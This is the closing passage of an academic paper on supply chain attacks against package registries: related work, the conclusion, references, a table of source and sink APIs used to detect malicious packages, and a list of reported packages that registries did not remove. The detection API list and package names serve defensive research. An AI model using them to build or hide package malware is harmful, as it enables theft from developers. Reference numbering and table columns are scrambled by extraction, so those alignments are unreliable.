+and threats of unmaintained packages) as highlighted in the
+Npm study. Since our work focuses on characterizing supply
+chain attacks, we do not go further into risk quantification and
+comparison among different registries.
+
+Package Management Security. Previous works studied the
+design and implementation of package managers and proposed
+attacks [75], [76] and defenses [77]–[79]. These works focus
+on designing a more secure package manager with properties
+such as compromise-resilience and supply chain integrity.
+In addition, due to the rising number of vulnerabilities and
+malware in the Npm ecosystem, various works [8]–[12], [80],
+[81] have been proposed to find new vulnerabilities, isolate
+untrusted packages, evaluate risks and remediate issues. Our
+work differs from prior work by studying a corpus of real-
+world supply chain attacks against package managers and
+proposing actionable improvements and suggestions.
+
+Security Tools. We prototype the vetting pipeline in an
+extensible way such that more tools can be added to the
+pipeline to generate better results. For example, static analysis
+tools for various languages [20], [82]–[88] and binaries [89],
+[90] can possibly generate more accurate and comprehensive
+results. Dynamic analysis tools [51], [52], [68], [91]–[95]
+can increase dynamic code coverage and provide support
+
+13
+
+for various platforms and environments. In addition, existing
+threat intelligence services such as VirusTotal [96] and security
+blogs [97] can provide information for the indicators (e.g. file
+hash, URL, IP) identified by analysis tools, thus automating
+the true positive verification process for known attacks.
+
+VII. CONCLUSION
+
+To systematically study the recent supply chain attacks in
+the package manager ecosystem, we propose a comparative
+framework, which reveals relationships among stakeholders.
+We pinpoint the root causes and summarize their attack vectors
+and malicious behaviors. Based on our insights, we compile
+well-known program analysis techniques such as metadata,
+static, and dynamic analysis into a large scale analysis pipeline,
+to reveal various aspects of packages and help detect malicious
+packages. Through iterative verification, we identified and
+reported 7 malware in PyPI and 41 malware in Npm and 291
+malware in RubyGems, out of which, 278 (82%) have been
+removed and 3 have been assigned CVEs.
+
+We will open source the analysis pipeline and provide the
+collected malware samples for research purpose on request, to
+aid future research on improving security of package managers
+and defending supply chain attacks. We also invite the com-
+munity to improve it and RMs to invest in deploying them to
+set a minimum security bar.
+
+ACKNOWLEDGMENT
+
+The authors would like to thank the anonymous reviewers
+for their constructive comments and feedback. We also thank
+Professor William Enck for his guidance while shepherding
+this paper. This work was supported, in part, by ONR under
+grants N00014-17-1-2895, N00014-15-1-2162, N00014-18-1-
+2662 and N00014-19-1-2179, NSF under Award 1916550,
+and Cisco Systems under an unrestricted gift. Any opinions,
+findings, and conclusions in this paper are those of the authors
+and do not necessarily reflect the views of our sponsors or
+collaborators.
+
+REFERENCES
+
+[1]
+
+[2]
+
+J. Forcier, P. Bissex, and W. J. Chun, Python web development with
+Django. Addison-Wesley Professional, 2008.
+P. M. Mulone and M. Reingart, web2py Application Development
+Cookbook. Packt Publishing Ltd, 2012.
+
+[3] M. Grinberg, Flask web development: developing web applications with
+
+[4]
+
+[5]
+
+python. " O’Reilly Media, Inc.", 2018.
+J. Foundation and other contributors, Postmortem for malicious pack-
+ages published on july 12th, 2018, Jul. 2018. [Online]. Available:
+https://eslint.org/blog/2018/07/postmortem- for- malicious- package-
+publishes.
+J. Koljonen, Warning! is rest-client 1.6.13 hijacked? Aug. 2019. [On-
+line]. Available: https://github.com/rest-client/rest-client/issues/713.
+
+[6] Bertus, Cryptocurrency clipboard hijacker discovered in pypi reposi-
+tory, Oct. 2018. [Online]. Available: https://medium.com/@bertusk/
+cryptocurrency - clipboard - hijacker - discovered - in - pypi - repository -
+b66b8a534a8.
+
+[7] N. P. Tschacher, “Typosquatting in programming language package
+managers,” Bachelor’s thesis, Universität Hamburg, Fachbereich Infor-
+matik, Jun. 2016.
+
+[8] M. Zimmermann, C.-A. Staicu, C. Tenny, and M. Pradel, “Small world
+with high risks: A study of security threats in the npm ecosystem,” in
+Proc. 28th USENIX Sec., Santa Clara, CA, Aug. 2019.
+
+[9] N. Vasilakis, B. Karel, N. Roessler, N. Dautenhahn, A. DeHon, and
+J. M. Smith, “Breakapp: Automated, flexible application compartmen-
+talization,” Feb. 2018.
+
+[10] C.-A. Staicu, M. Pradel, and B. Livshits, “Synode: Understanding and
+automatically preventing injection attacks on node. js,” in Proc. 2018
+NDSS, San Diego, CA, Feb. 2018.
+J. C. Davis, E. R. Williamson, and D. Lee, “A sense of time for
+javascript and node. js: First-class timeouts as a cure for event handler
+poisoning,” in Proc. 27th USENIX Sec., Baltimore, MD, Aug. 2018.
+
+[11]
+
+[12] C.-A. Staicu and M. Pradel, “Freezing the web: A study of redos
+vulnerabilities in javascript-based web servers,” in Proc. 27th USENIX
+Sec., Baltimore, MD, Aug. 2018.
+
+[13] C. Cimpanu, Hacker backdoors popular javascript library to steal
+bitcoin funds, Nov. 2018. [Online]. Available: https://www.zdnet.com/
+article/hacker- backdoors- popular- javascript- library- to- steal- bitcoin-
+funds/.
+[14] N. Inc., Plot
+
+to steal cryptocurrency foiled by the npm security
+team, May 2019. [Online]. Available: https : / / blog . npmjs . org / post /
+185397814280/plot-to-steal-cryptocurrency-foiled-by-the-npm.
+L. Tal, The state of open source security report, Feb. 2019. [Online].
+Available: https://snyk.io/opensourcesecurity-2019/.
+
+[15]
+
+[16] R. Loden, Malware in ‘active-support‘ gem, Aug. 2018. [Online].
+
+Available: https://hackerone.com/reports/392311.
+
+[17] C. Cimpanu, Malware found in arch linux aur package repository, Jul.
+2018. [Online]. Available: https://www.bleepingcomputer.com/news/
+security/malware-found-in-arch-linux-aur-package-repository/.
+[18] N. Inc., New pgp machinery, Apr. 2018. [Online]. Available: https :
+
+[19]
+
+[20]
+
+//blog.npmjs.org/post/172999548390/new-pgp-machinery.
+E. W. Durbin, Use two-factor auth to improve your pypi account’s
+security, May 2019. [Online]. Available: https://blog.python.org/2019/
+05/use-two-factor-auth-to-improve-your.html.
+S. Arzt and E. Bodden, “Stubdroid: Automatic inference of precise
+data-flow summaries for the android framework,” in Proc. 38th Inter-
+national Conference on Software Engineering (ICSE), Austin, Texas,
+May 2016.
+
+[21] M. Justicz, Remote code execution on packagist.org, Aug. 2018.
+[Online]. Available: https : / / justi . cz / security / 2018 / 08 / 28 / packagist -
+org-rce.html.
+
+[22] M. Justicz, Remote code execution on rubygems.org, Oct. 2017. [On-
+line]. Available: https://justi.cz/security/2017/10/07/rubygems- org-
+rce.html.
+
+[23] N. Inc., ‘crossenv‘ malware on the npm registry, Aug. 2017. [Online].
+Available: https://blog.npmjs.org/post/163723642530/crossenv-malwar
+e-on-the-npm-registry.
+
+[24] A. Almubayed, “Practical approach to automate the discovery and
+eradication of opensource software vulnerabilities at scale,” Blackhat
+USA, 2019.
+fate0, Package phishing, Jun. 2017. [Online]. Available: http://blog.
+fatezero.org/2017/06/01/package-fishing/.
+
+[25]
+
+[26] M. Braun, A confusing dependency, Dec. 2018. [Online]. Available:
+
+https://blog.autsoft.hu/a-confusing-dependency/.
+
+[28]
+
+[27] A. Baldwin, The package destroyer-of-worlds contained malicious
+code, May 2019. [Online]. Available: https : / / www . npmjs . com /
+advisories/890.
+T. Costa, Strong_password v0.0.7 rubygem hijacked, Jul. 2019. [On-
+line]. Available: https : / / withatwist . dev / strong - password - rubygem -
+hijacked.html.
+L. Tal, Malicious remote code execution backdoor discovered in the
+popular bootstrap-sass ruby gem, Apr. 2019. [Online]. Available: https:
+//snyk.io/blog/malicious-remote-code-execution-backdoor-discovered-
+in-the-popular-bootstrap-sass-ruby-gem/.
+
+[29]
+
+[30] N. Inc., Reported malicious module: Getcookies, May 2018. [Online].
+Available: https://blog.npmjs.org/post/173526807575/reported-malicio
+us-module-getcookies.
+
+[31] Ö. M. Akku¸s, Defcon: Webmin 1.920 unauthenticated remote command
+execution, Aug. 2019. [Online]. Available: https : / / www . pentest . co
+m . tr / exploits / DEFCON - Webmin - 1920 - Unauthenticated - Remote -
+Command-Execution.html.
+
+[32] H. Garrood, Malicious code in the purescript npm installer, Jul. 2019.
+[Online]. Available: https://harry.garrood.me/blog/malicious-code-in-
+purescript-npm-installer/.
+
+[33] N. Inc., Security advisories for npm, Aug. 2019. [Online]. Available:
+
+[34]
+
+https://www.npmjs.com/advisories.
+S.-C. Advisory, Ten malicious libraries found on pypi - python package
+index, Sep. 2017. [Online]. Available: http://www.nbu.gov.sk/skcsirt-
+sa-20170909-pypi/.
+
+[35] C. Cimpanu, 17 backdoored docker images removed from docker hub,
+Jun. 2018. [Online]. Available: https://www.bleepingcomputer.com/
+
+14
+
+news/security/17- backdoored- docker- images- removed- from- docker-
+hub/.
+
+[37]
+
+[36] A. Kujawa, Why is malwarebytes blocking coinhive? Oct. 2017. [On-
+line]. Available: https://blog.malwarebytes.com/security- world/2017/
+10/why-is-malwarebytes-blocking-coinhive/.
+Logix, Malware found in the ubuntu snap store, May 2018. [Online].
+Available: https://www.linuxuprising.com/2018/05/malware-found-in-
+ubuntu-snap-store.html.
+J. Wright, Hunting malicious npm packages, Aug. 2017. [Online].
+Available: https://duo.com/decipher/hunting-malicious-npm-packages.
+[39] A. Miller, Sourmint: Malicious code, ad fraud, and data leak in ios,
+Aug. 2020. [Online]. Available: https://snyk.io/blog/sourmint-malicio
+us-code-ad-fraud-and-data-leak-in-ios/.
+
+[38]
+
+[40] C. Cimpanu, Backdoored python library caught stealing ssh creden-
+tials, May 2018. [Online]. Available: https://www.bleepingcomputer.
+com/news/security/backdoored- python- library- caught- stealing- ssh-
+credentials/.
+
+[41] N. Inc., All versions of discord.js-user contain malicious code. the
+package uploads the user’s discord token to a remote server. Sep. 2019.
+[Online]. Available: https://www.npmjs.com/advisories/1177.
+P. S. Foundation, The ast module helps python applications to process
+trees of the python abstract syntax grammar, Aug. 2019. [Online].
+Available: https://docs.python.org/3/library/ast.html.
+
+[42]
+
+[43] G. M. Bravo, Ecmascript parsing infrastructure for multipurpose
+analysis, Aug. 2018. [Online]. Available: https://github.com/Kronuz/
+esprima-python.
+
+[44] whitequark, Parser is a production-ready ruby parser written in pure
+ruby. Aug. 2019. [Online]. Available: https://github.com/whitequark/
+parser.
+
+[45] N. Popov, A php parser written in php, Jul. 2019. [Online]. Available:
+
+[46]
+
+https://github.com/nikic/PHP-Parser.
+python-security, A static analysis tool for detecting security vulner-
+abilities in python web applications, Jul. 2018. [Online]. Available:
+https://github.com/python-security/pyt.
+
+[47] N. Patnaik and S. Sahoo, “Javascript static security analysis made easy
+
+[48]
+
+with jsprime,” Blackhat USA, 2013.
+S. Inc., A static analysis security vulnerability scanner for ruby on
+rails applications, May 2019. [Online]. Available: https://github.com/
+presidentbeef/brakeman.
+
+[49] D. Inc., Modernize your applications, accelerate innovation securely
+build, share and run modern applications anywhere, Aug. 2019.
+[Online]. Available: https://www.docker.com.
+
+[50] G. Borello, “System and application monitoring and troubleshooting
+
+with sysdig,” 2015.
+
+[51] R. McGrath and W. Akkerman, Source forge strace project, 2004.
+[52]
+
+J. Mauro, DTrace: Dynamic Tracing in Oracle® Solaris, Mac OS X,
+and FreeBSD. Prentice Hall, 2011.
+
+[53] M. Weber, Detecting malicious campaigns with machine learning, Oct.
+2018. [Online]. Available: https://unit42.paloaltonetworks.com/unit42-
+detecting-malicious-campaigns-machine-learning/.
+E. Therond, A static analyzer for security purposes. only php language
+is currently supported, Dec. 2018. [Online]. Available: https://github.
+com/designsecurity/progpilot.
+
+[54]
+
+[55] A. A. Project, Airflow is a platform to programmatically author,
+schedule and monitor workflows. Aug. 2019. [Online]. Available: https:
+//airflow.apache.org/.
+
+[56] CeleryProject, Celery: Distributed Task Queue, 2019. [Online]. Avail-
+
+[57]
+
+able: http://www.celeryproject.org.
+Z. Buhman, Ptpb.pw permanent shutdown, Mar. 2019. [Online]. Avail-
+able: https://github.com/ptpb/pb/issues/246.
+
+[58] D. Kirat, G. Vigna, and C. Kruegel, “Barecloud: Bare-metal analysis-
+based evasive malware detection,” in Proc. 23rd USENIX Sec., San
+Diego, CA, Aug. 2014.
+
+[59] D. Kirat and G. Vigna, “Malgene: Automatic extraction of malware
+analysis evasion signature,” in Proc. 22nd ACM CCS, Denver, Col-
+orado, Oct. 2015.
+
+[60] A. Jadhav, D. Vidyarthi, and M. Hemavathy, “Evolution of evasive
+malwares: A survey,” in 2016 International Conference on Compu-
+tational Techniques in Information and Communication Technologies
+(ICCTICT), IEEE, 2016, pp. 641–646.
+
+[61] Y. Gao, Z. Lu, and Y. Luo, “Survey on malware anti-analysis,” in
+Fifth International Conference on Intelligent Control and Information
+Processing, IEEE, 2014, pp. 270–275.
+
+[62] A. Bulazel and B. Yener, “A survey on automated dynamic mal-
+ware analysis evasion and counter-evasion: Pc, mobile, and web,”
+
+in Proceedings of the 1st Reversing and Offensive-oriented Trends
+Symposium, ACM, 2017, p. 2.
+
+[63] N. Inc., All versions of fast-requests contain obfuscated malware that
+uploads discord user tokens to a remote server, Sep. 2019. [Online].
+Available: https://www.npmjs.com/advisories/1086.
+
+[64] Bertus, Detecting cyber attacks in the python package index (pypi), Oct.
+2018. [Online]. Available: https://medium.com/@bertusk/detecting-
+cyber-attacks-in-the-python-package-index-pypi-61ab2b585c67.
+P. OKane, S. Sezer, and K. McLaughlin, “Obfuscation: The hidden
+malware,” May 2011.
+
+[65]
+
+[66] A. Fass, M. Backes, and B. Stock, “Hidenoseek: Camouflaging mali-
+cious javascript in benign asts,” in Proc. 26th ACM CCS, London, UK,
+Nov. 2019.
+
+[67] Y. Fratantonio, A. Bianchi, W. Robertson, E. Kirda, C. Kruegel, and
+G. Vigna, “Triggerscope: Towards detecting logic bombs in android
+applications,” in Proc. 37th IEEE S&P, San Jose, CA, May 2016.
+
+[68] K. Kim, I. L. Kim, C. H. Kim, Y. Kwon, Y. Zheng, X. Zhang, and
+D. Xu, “J-force: Forced execution on javascript,” in Proceedings of the
+26th international conference on World Wide Web, 2017.
+
+[69] G. Li, E. Andreasen, and I. Ghosh, “Symjs: Automatic symbolic
+testing of javascript web applications,” in Proc. 22nd ACM SIGSOFT
+Symposium on the Foundations of Software Engineering (FSE), Hong
+Kong, Nov. 2014.
+J. Corbet, An attempt to backdoor the kernel, Nov. 2003. [Online].
+Available: https://lwn.net/Articles/57135/.
+
+[70]
+
+[71] C. Xiao, Novel malware xcodeghost modifies xcode, infects apple ios
+apps and hits app store, Sep. 2015. [Online]. Available: https://unit42.
+paloaltonetworks . com / novel - malware - xcodeghost - modifies - xcode -
+infects-apple-ios-apps-and-hits-app-store/.
+
+[76]
+
+[74]
+
+[73]
+
+[75]
+
+[72] K. Zetter, Researchers solve juniper backdoor mystery; signs point to
+nsa, Dec. 2015. [Online]. Available: https://www.wired.com/2015/12/
+researchers-solve-the-juniper-mystery-and-they-say-its-partially-the-
+nsas-fault/.
+L. H. Newman, Inside the unnerving supply chain attack that corrupted
+ccleaner, Apr. 2018. [Online]. Available: https://www.wired.com/story/
+inside-the-unnerving-supply-chain-attack-that-corrupted-ccleaner/.
+L. H. Newman, Hack brief: How to check your computer for asus
+update malware, Mar. 2019. [Online]. Available: https://www.wired.
+com/story/asus-software-update-hack/.
+J. Cappos, J. Samuel, S. Baker, and J. H. Hartman, “Package man-
+agement security,” University of Arizona Technical Report, pp. 08–02,
+2008.
+J. Cappos, J. Samuel, S. Baker, and J. H. Hartman, “A look in the
+mirror: Attacks on package managers,” in Proc. 15th ACM CCS,
+Alexandria, VA, Oct. 2008.
+T. K. Kuppusamy, S. Torres-Arias, V. Diaz, and J. Cappos, “Diplomat:
+Using delegations to protect community repositories,” in Proc. 13th
+USENIX NSDI, Santa Clara, CA, Mar. 2016.
+T. K. Kuppusamy, V. Diaz, and J. Cappos, “Mercury: Bandwidth-
+effective prevention of rollback attacks against community reposito-
+ries,” in Proc. 2017 USENIX Annual Technical Conference (ATC),
+Santa Clara, CA, Jul. 2017.
+S. Torres-Arias, H. Afzali, T. K. Kuppusamy, R. Curtmola, and
+J. Cappos, “In-toto: Providing farm-to-table guarantees for bits and
+bytes,” in Proc. 28th USENIX Sec., Santa Clara, CA, Aug. 2019.
+[80] A. Decan, T. Mens, and E. Constantinou, “On the impact of security
+vulnerabilities in the npm package dependency network,” in Proc.
+15th Working Conference on Mining Software Repositories (MSR),
+Gothenburg, Sweden, May 2018.
+
+[77]
+
+[78]
+
+[79]
+
+[82]
+
+[81] K. Garrett, G. Ferreira, L. Jia, J. Sunshine, and C. Kästner, “Detecting
+suspicious package updates,” in Proceedings of the 41st International
+Conference on Software Engineering: New Ideas and Emerging Results,
+IEEE Press, 2019, pp. 13–16.
+P. C. Q. Authority, Bandit is a tool designed to find common security
+issues in python code, Jul. 2018. [Online]. Available: https://github.
+com/PyCQA/bandit.
+T. N. S. Platform, Node security platform command-line tool, May
+2018. [Online]. Available: https://github.com/nodesecurity/nsp.
+S. Taute, A javascript malware analysis tool, Jan. 2015. [Online].
+Available: https://github.com/svent/jsdetox.
+
+[83]
+
+[84]
+
+[85] A. Madan, S. Muppidi, N. Patel, and A. Buecker, “Securely adopting
+mobile technology innovations for your enterprise using ibm security
+solutions,” Redguide for Business Leaders, IBM Corp, pp. 1–42, 2013.
+[86] N. System, Detect potentially malicious php files, Jul. 2018. [Online].
+Available: https://github.com/nbs-system/php-malware-finder.
+
+15
+
+[87] Rubysec, Patch-level verification for bundler, Dec. 2017. [Online].
+
+[88]
+
+[89]
+
+Available: https://github.com/rubysec/bundler-audit.
+S. Arzt, S. Rasthofer, C. Fritz, E. Bodden, A. Bartel, J. Klein, Y. Le
+Traon, D. Octeau, and P. McDaniel, “Flowdroid: Precise context, flow,
+field, object-sensitive and lifecycle-aware taint analysis for android
+apps,” Jun. 2014.
+F. Wang and Y. Shoshitaishvili, “Angr-the next generation of binary
+analysis,” in Cybersecurity Development (SecDev), 2017 IEEE, IEEE,
+2017, pp. 8–9.
+T. Kojm, Clamav, 2004.
+
+[90]
+[91] D. Bruening, Qz: Dynamorio: Dynamic instrumentation tool platform,
+Jul. 2018. [Online]. Available: https://github.com/DynamoRIO/dynam
+orio.
+
+[92] RunKit, Runkit is node prototyping, Jul. 2018. [Online]. Available: htt
+
+ps://runkit.com/home.
+
+[93] Q. Chen and A. Kapravelos, “Mystique: Uncovering information leak-
+age from browser extensions,” in Proc. 25th ACM CCS, Toronto, ON,
+Canada, Oct. 2018.
+
+[94] A. Kapravelos, C. Grier, N. Chachra, C. Kruegel, G. Vigna, and V.
+Paxson, “Hulk: Eliciting malicious behavior in browser extensions,” in
+Proc. 23rd USENIX Sec., San Diego, CA, Aug. 2014.
+T. Reed and M. Grenier, “Osquery - windows, macos, linux monitoring
+and intrusion detection,” 2017.
+
+[95]
+
+[96] V. Total, “Virustotal-free online virus, malware and url scanner,”
+
+Online: https://www. virustotal.com/en, 2012.
+
+[97] Wikipedia contributors, Bleeping computer — Wikipedia,
+
+the free
+encyclopedia, 2020. [Online]. Available: https://en.wikipedia.org/w/
+index.php?title=Bleeping_Computer&oldid=945358309.
+
+[98] R. Duan, O. Alrawi, R. P. Kasturi, R. Elder, B. Saltaformaggio, and
+W. Lee, Measuring and preventing supply chain attacks on package
+managers, 2020. [Online]. Available: https://github.com/osssanitizer/
+maloss/tree/master/config.
+
+[99] R. Duan, O. Alrawi, R. P. Kasturi, R. Elder, B. Saltaformaggio, and
+W. Lee, Measuring and preventing supply chain attacks on package
+managers, 2020. [Online]. Available: https://github.com/osssanitizer/
+maloss/tree/master/malware.
+
+16
+
+TABLE V: Examples and statistics of manually labeled APIs. The full list of labeled APIs is available in our project source
+code repository [98].
+
+APPENDIX
+
+Runtime
+
+Type
+
+Network
+
+Python
+
+Filesystem
+
+Process
+Code Generation
+
+Network
+
+Node.js
+
+Filesystem
+
+Process
+Code Generation
+
+Network
+
+Ruby
+
+Filesystem
+
+Process
+Code Generation
+
+Source
+Sink
+Source
+Sink
+Sink
+Sink
+Source
+Sink
+Source
+Sink
+Sink
+Sink
+Source
+Sink
+Source
+Sink
+Sink
+Sink
+
+Example
+socket.recv, urllib.urlretrieve, ssl.SSLSocket.read, http.client.HTTPSConnection.request
+socket.send, ssl.SSLSocket.send, smtplib.SMTP_SSL.sendmail, http.server.HTTPServer
+os.read, fileinput.input, tarfile.open, http.cookiejar.FileCookieJar.load
+os.write, shutil.rmtree, tempfile.NamedTemporaryFile.write, pathlib.Path.rmdir
+os.popen, subprocess.Popen, multiprocessing.Process, concurrent.futures.Executor
+eval, ctypes.CDLL, code.InteractiveInterpreter.runsource, compileall.compile_file
+https.get, socket.connect, dgram.createSocket, net.createConnection
+socket.send, session.post, request.write, http2stream.respond
+fs.readFile, fs.readFileSync, fsPromises.readFile, fsPromises.readdir
+fs.writeFile, fs.rmdir, filehandle.appendFile, fsPromises.writeFile
+child_process.exec, child_process.spawnSync, subprocess.send, cluster.Worker.send
+eval, script.runInNewContext, vm.runInContext, WebAssembly.compile
+Socket.recvfrom, UDPSocket.recvfrom_nonblock, Net::HTTP.get, Net::FTP.get
+Socket.send, UDPSocket.send, Net::HTTP.post, Net::SMTP.sendmail
+IO.read, IO.readlines, Readline.readline, File.open
+IO.write, IO.pwrite, FileUtils.rmdir, FileUtils.copy
+spawn, system, Process.new, Process.fork,
+eval, load, Binding.eval, RubyVM::InstructionSequence.eval
+
+Count
+58
+46
+64
+34
+72
+45
+24
+34
+16
+34
+23
+15
+61
+52
+35
+44
+19
+12
+
+TABLE VI: The listed packages are the ones that are reported by the authors but not removed by registry maintainers. The full
+list of packages reported by the authors and the community is available in our project source code repository [99].
+
+Package Names
+
+ikst, mktmpio, npm_scripts_test_metrics,
+botbait, npmtracker, p4d-rpi-tools,
+install-stats, scrimba,
+rsa-csr, ecdsa-csr, greenlock-ssh-
+fingerprint, jwk-to-ssh, rsa-compat, ssh-to-jwk, tysapi, zenapi, majuro, yummy-
+bolts, ping-me-maybe, avo
+
+igniteui-cli, uasn1,
+
+gemsploit
+restclient, multijson, awesomeprint, coffeescript, netssh, awssdk, concurren-
+truby, miniportile, awssdkcore, mimetypes, netscp, threadsafe, awssdkresources,
+rbinotify, rubygemsupdate,
+jqueryrails, sassrails, coffeescriptsource, racktest,
+rubygemsbundler, coffeerails, httpcookie, multixml, rspecexpectations, method-
+source, multipartpost, unfext, domainname, rspeccore, rbfsevent, rspecsupport,
+railsdeprecatedsanitizer, rspecmocks, rackprotection, railshtmlsanitizer, mime-
+typesdata, railsdomtesting, sprocketsrails,
+
+Reason
+The Npm maintainers stated that they currently don’t have a policy
+to define user tracking versus information stealing and therefore
+they didn’t remove these packages. In fact, one of the reported
+packages, botbait, is developed by the Npm team and used for
+bot tracking.
+Removed by the RubyGems maintainers on May 15, 2020.
+These gems are proof-of-concept packages from third-party that
+claim to be typo-guards without proof of their own innocence.
+The RubyGems maintainers didn’t remove them because they
+these packages don’t have explicit malicious
+mentioned that
+behaviors.
+
+17
+
+
